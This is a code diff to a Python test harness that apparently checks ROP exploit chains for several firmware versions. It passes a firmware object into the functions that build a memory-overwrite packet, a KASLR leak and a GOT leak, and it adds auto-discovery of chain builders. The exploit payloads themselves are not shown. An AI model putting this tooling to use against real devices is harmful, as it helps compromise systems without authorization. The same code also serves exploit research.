@@ -439,9 +439,11 @@ def classify_qword(val, sn, lc, lk, N, LC, LK):
 
 def verify_chains(fw):
     import exploit
-    from rop import set_firmware, wrap
+    from rop import wrap
+    from offsets import Firmware
+    fw_obj = Firmware(fw)
     with contextlib.redirect_stdout(io.StringIO()):
-        exploit._load_exploit_offsets(fw); set_firmware(fw)
+        exploit._load_exploit_offsets(fw)
     sn, lc, lk = SCENET[fw], LC_GADGETS[fw], LK_WRAPPERS[fw]
     N, LC, LK = DUMMY_N, DUMMY_LC, DUMMY_LK
     p, f, fails = 0, 0, []
@@ -461,7 +463,7 @@ def verify_chains(fw):
         from exploit import compute_chunk_off, DS_OFF
         txid, cid, iaid = b'\xaa\xbb\xcc', b'\x00' * 14, struct.pack('>I', 0x12345678)
         with contextlib.redirect_stdout(io.StringIO()):
-            pkt = exploit.craft_rop_overwrite(N, LC, LK, 0x64, 236, 244, txid, cid, iaid)
+            pkt = exploit.craft_rop_overwrite(N, LC, LK, 0x64, 236, 244, txid, cid, iaid, fw=fw_obj)
         ds_outer = 0x64 + DS_OFF; rop_start = ds_outer + 0x214
         end = len(pkt)
         while end > rop_start + 8 and pkt[end-8:end] == b'\x00' * 8: end -= 8
@@ -472,7 +474,7 @@ def verify_chains(fw):
         from kaslr_leak import build_kaslr_leak
         BUF = N + sn['buf_recv']
         chain = build_kaslr_leak(N, LC, LK, BUF + 0x50, BUF + 0x1000, BUF + 0x40000,
-                                 payload_size=0x1000)
+                                 payload_size=0x1000, fw=fw_obj)
         payload = wrap(chain, BUF)
         _check_chain('KASLR leak', payload)
         if len(payload) > 0x500: f += 1; fails.append(f'KASLR leak too large: {len(payload)} > 1280')
@@ -488,6 +490,41 @@ def verify_chains(fw):
             else: f += 1; fails.append(f'GOT target mismatch: 0x{got_val:X}')
         else: f += 1; fails.append('GOT target offset past packet')
     except Exception as e: f += 1; fails.append(f'GOT leak build failed: {e}')
+
+    # Discover and verify all build_chain_* functions in chains/
+    BUF = N + sn['buf_recv']
+    ko = KERNEL.get(fw, {})
+    chains_dir = os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), 'chains')
+    for fname in sorted(os.listdir(chains_dir)):
+        if not fname.endswith('.py') or fname.startswith('_'):
+            continue
+        mod_name = f'chains.{fname[:-3]}'
+        try:
+            mod = importlib.import_module(mod_name)
+        except Exception:
+            continue
+        for attr_name in sorted(dir(mod)):
+            if not attr_name.startswith('build_chain_'):
+                continue
+            func = getattr(mod, attr_name)
+            chain_name = attr_name.replace('build_chain_', '')
+            try:
+                import inspect
+                sig = inspect.signature(func)
+                kwargs = {}
+                if 'fw' in sig.parameters:
+                    kwargs['fw'] = fw_obj
+                if 'buf_data_off' in sig.parameters:
+                    kwargs['buf_data_off'] = sn['buf_recv']
+                with contextlib.redirect_stdout(io.StringIO()):
+                    chain_bytes = func(N, LC, LK, BUF + 0x50, 0xFFFFFFFF80000000,
+                                       ko, **kwargs)
+                if isinstance(chain_bytes, (bytes, bytearray)):
+                    _check_chain(chain_name, chain_bytes)
+                else:
+                    p += 1  # built without error, non-bytes return (e.g. tuple)
+            except Exception as e:
+                f += 1; fails.append(f'{chain_name} build failed: {e}')
 
     return p, f, fails
 
